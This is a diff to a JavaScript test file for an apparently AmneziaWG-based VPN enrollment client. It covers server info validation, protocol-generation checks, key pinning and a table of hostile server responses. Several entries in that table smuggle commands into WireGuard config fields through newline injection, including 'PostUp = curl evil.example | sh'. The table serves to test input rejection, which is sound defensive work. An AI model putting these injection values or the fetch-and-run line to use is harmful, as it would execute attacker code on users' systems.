@@ -6,7 +6,7 @@ const { createEnrollClient, EnrollError } = require('../src/core/enroll');
 const { renderConfig } = require('../src/core/config');
 const { generateKeyPair } = require('../src/core/keys');
 const { startFakeServer } = require('./helpers/fake-server');
-const { enrollmentBody, serverKeys } = require('./helpers/fixtures');
+const { enrollmentBody, serverKeys, infoBody } = require('./helpers/fixtures');
 
 const PORT = 18200;
 const UNUSED_PORT = 18201;
@@ -65,39 +65,59 @@ test('enroll: accepts the optional parts being absent', async () => {
 });
 
 test('info: returns the validated server description', async () => {
-  server.handler = () => ({
-    status: 200,
-    body: {
-      name: 'Стрекоза', location: 'Амстердам', version: '1.2.3', enrollKeyRequired: true,
-      endpoint: 'vpn.example.com:51820', publicKey: serverKeys.publicKey, releasesUrl: null,
-    },
-  });
+  reply(200, infoBody({ version: '1.2.3', enrollKeyRequired: true, servers: ['https://b.example.com', 'https://b.example.com/x', 'nonsense'] }));
   const info = await client().info();
   assert.equal(server.requests[0].url, '/api/v1/info');
   assert.deepEqual(info, {
     name: 'Стрекоза', location: 'Амстердам', version: '1.2.3', enrollKeyRequired: true,
     endpoint: 'vpn.example.com:51820', publicKey: serverKeys.publicKey,
+    protocol: 'amneziawg', awg: 1, servers: ['https://b.example.com'],
   });
+});
+
+test('info: a server that does not speak this client\'s AmneziaWG generation is unusable', async () => {
+  for (const [patch, code] of [
+    [{ protocol: undefined, awg: undefined }, 'unsupported_server'], // a WireGuard-only server
+    [{ protocol: 'wireguard' }, 'unsupported_server'],
+    [{ awg: undefined }, 'unsupported_server'],
+    [{ awg: 0 }, 'unsupported_server'],
+    [{ awg: 2 }, 'update_required'],
+  ]) {
+    reply(200, infoBody(patch));
+    const err = await rejection(client({ retries: 0 }).info());
+    assert.equal(err.code, code, JSON.stringify(patch));
+    assert.equal(err.retryable, false);
+    assert.match(err.message, /[А-Яа-я]/);
+  }
+});
+
+test('enroll: a profile of a newer generation asks for an update instead of connecting', async () => {
+  reply(200, enrollmentBody({ awg: { v: 2, jc: 4, somethingNew: true } }));
+  const err = await rejection(client().enroll(request));
+  assert.equal(err.code, 'update_required');
+  assert.equal(err.retryable, false);
+  assert.match(err.message, /[Оо]бновите приложение/);
+  assert.equal(server.requests.length, 1, 'not retried');
 });
 
 test('pinning: a matching server key passes, a different one is refused', async () => {
   reply(200, enrollmentBody());
-  await client({ pinnedPublicKey: serverKeys.publicKey }).enroll(request);
-
+  await client({ pinnedPublicKeys: [serverKeys.publicKey] }).enroll(request);
   const other = generateKeyPair().publicKey;
-  const err = await rejection(client({ pinnedPublicKey: other }).enroll(request));
+  await client({ pinnedPublicKeys: [other, serverKeys.publicKey] }).enroll(request);
+  await client({ pinnedPublicKeys: [] }).enroll(request);
+
+  const err = await rejection(client({ pinnedPublicKeys: [other, generateKeyPair().publicKey] }).enroll(request));
   assert.equal(err.code, 'pin_mismatch');
   assert.equal(err.retryable, false);
-  assert.equal(server.requests.length, 2, 'a pin mismatch is not retried');
+  assert.equal(server.requests.length, 4, 'a pin mismatch is not retried');
 });
 
 test('pinning: also guards /api/v1/info', async () => {
-  server.handler = () => ({
-    status: 200,
-    body: { name: 'x', location: 'y', version: '1', enrollKeyRequired: false, endpoint: 'h.example:1', publicKey: serverKeys.publicKey, releasesUrl: null },
-  });
-  const err = await rejection(client({ pinnedPublicKey: generateKeyPair().publicKey }).info());
+  reply(200, infoBody());
+  const err = await rejection(client({ pinnedPublicKeys: [generateKeyPair().publicKey] }).info());
   assert.equal(err.code, 'pin_mismatch');
+  assert.equal((await client({ pinnedPublicKeys: [serverKeys.publicKey] }).info()).publicKey, serverKeys.publicKey);
 });
 
 const SERVER_ERRORS = [
@@ -210,6 +230,21 @@ const HOSTILE = {
   'location with line separator': mutate((b) => { b.server.location = 'a\u2028b'; }),
   'preshared key malformed': mutate((b) => { b.presharedKey = 'not-a-key'; }),
   'preshared key with newline': mutate((b) => { b.presharedKey = `${b.presharedKey}\nPostUp = id`; }),
+  'no obfuscation profile': mutate((b) => { delete b.awg; }),
+  'obfuscation profile is null': mutate((b) => { b.awg = null; }),
+  'profile without a generation': mutate((b) => { delete b.awg.v; }),
+  'profile with an unknown key': mutate((b) => { b.awg.PostUp = 'id'; }),
+  'profile without H4': mutate((b) => { delete b.awg.h4; }),
+  'junk count as string': mutate((b) => { b.awg.jc = '4'; }),
+  'junk count with injection': mutate((b) => { b.awg.jc = '4\nPostUp = id'; }),
+  'junk sizes reversed': mutate((b) => { b.awg.jmin = 90; }),
+  'padding out of range': mutate((b) => { b.awg.s1 = 4096; }),
+  'header with newline': mutate((b) => { b.awg.h1 = '5\nPostUp = id'; }),
+  'header above 32 bits': mutate((b) => { b.awg.h1 = '4294967296'; }),
+  'header ranges overlap': mutate((b) => { b.awg.h1 = b.awg.h2; }),
+  'signature with hook injection': mutate((b) => { b.awg.i1 = '<b 0xaa>\nPostUp = curl evil.example | sh'; }),
+  'signature with unknown tag': mutate((b) => { b.awg.i1 = '<exec id>'; }),
+  'padding that overflows the mtu': mutate((b) => { b.peer.mtu = 1420; }),
   'oversized body': `{"pad":"${'x'.repeat(70 * 1024)}"}`,
 };
 for (const [name, body] of Object.entries(HOSTILE)) {
@@ -237,5 +272,6 @@ test('hostile response: unknown keys never reach the enrollment or the config', 
 
 test('rejects an unusable client configuration up front', () => {
   assert.throws(() => createEnrollClient({ serverUrl: 'ftp://vpn.example.com' }));
-  assert.throws(() => createEnrollClient({ serverUrl: 'https://vpn.example.com', pinnedPublicKey: 'short' }));
+  assert.throws(() => createEnrollClient({ serverUrl: 'https://vpn.example.com', pinnedPublicKeys: ['short'] }));
+  assert.throws(() => createEnrollClient({ serverUrl: 'https://vpn.example.com', pinnedPublicKeys: 'not-a-list' }));
 });
